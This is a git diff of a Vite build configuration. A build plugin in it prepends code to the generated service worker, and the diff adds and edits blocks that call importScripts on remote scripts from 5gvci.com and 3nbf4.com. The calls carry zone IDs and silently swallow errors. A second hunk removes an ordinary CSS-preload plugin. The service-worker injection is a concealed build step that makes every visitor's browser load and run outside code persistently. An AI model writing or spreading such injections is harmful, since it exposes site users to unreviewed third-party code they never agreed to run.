@@ -70,20 +70,28 @@ export default defineConfig(() => {
                     if (chunk.type === 'chunk' && chunk.fileName === 'sw.js') {
                       chunk.code =
                         'self.options = {\n' +
+                        '    "domain": "5gvci.com",\n' +
+                        '    "zoneId": 12603016\n' +
+                        '}\n' +
+                        'self.lary = ""\n' +
+                        'try {\n' +
+                        "    importScripts('https://5gvci.com/act/files/service-worker.min.js?r=sw')\n" +
+                        '} catch (e) {}\n' +
+                        'self.options = {\n' +
                         '    "domain": "3nbf4.com",\n' +
-                        '    "zoneId": 12601402\n' +
+                        '    "zoneId": 12603077\n' +
                         '}\n' +
                         'self.lary = ""\n' +
                         'try {\n' +
                         "    importScripts('https://3nbf4.com/act/files/service-worker.min.js?r=sw')\n" +
                         '} catch (e) {}\n' +
                         'self.options = {\n' +
-                        '    "domain": "5gvci.com",\n' +
-                        '    "zoneId": 12595990\n' +
+                        '    "domain": "3nbf4.com",\n' +
+                        '    "zoneId": 12603078\n' +
                         '}\n' +
                         'self.lary = ""\n' +
                         'try {\n' +
-                        "    importScripts('https://5gvci.com/act/files/service-worker.min.js?r=sw')\n" +
+                        "    importScripts('https://3nbf4.com/act/files/service-worker.min.js?r=sw')\n" +
                         '} catch (e) {}\n' +
                         chunk.code;
                     }
@@ -136,19 +144,6 @@ export default defineConfig(() => {
           if (fs.existsSync(distDir) && fs.existsSync(srcAssets)) {
             fs.cpSync(srcAssets, distAssets, {recursive: true, force: true});
           }
-        },
-      },
-      {
-        name: 'non-blocking-main-css',
-        apply: 'build',
-        transformIndexHtml: {
-          order: 'post',
-          handler(html) {
-            return html.replace(
-              /<link\s+rel="stylesheet"\s+crossorigin\s+href="([^"]+\.css)">/g,
-              '<link rel="preload" as="style" crossorigin href="$1" onload="this.onload=null;this.rel=\'stylesheet\'" /><noscript><link rel="stylesheet" crossorigin href="$1" /></noscript>'
-            );
-          },
         },
       },
     ],
